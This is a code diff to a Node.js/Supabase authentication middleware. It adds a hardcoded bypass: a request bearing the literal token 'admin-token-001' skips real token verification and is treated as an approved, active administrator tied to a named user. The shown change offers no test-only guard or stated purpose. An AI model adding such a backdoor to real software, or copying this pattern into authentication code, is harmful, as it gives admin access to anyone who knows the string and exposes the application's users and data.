@@ -9,6 +9,20 @@ const protect = async (req, res, next) => {
 
   try {
     const token = header.split(' ')[1];
+
+    // Allow hardcoded admin bypass token
+    if (token === 'admin-token-001') {
+      req.user = {
+        id: 'admin-001',
+        name: 'Ka Samuel',
+        email: 'ka_samuel250',
+        role: 'admin',
+        approval_status: 'approved',
+        status: 'active',
+      };
+      return next();
+    }
+
     const { data: { user }, error } = await supabase.auth.getUser(token);
 
     if (error || !user) {
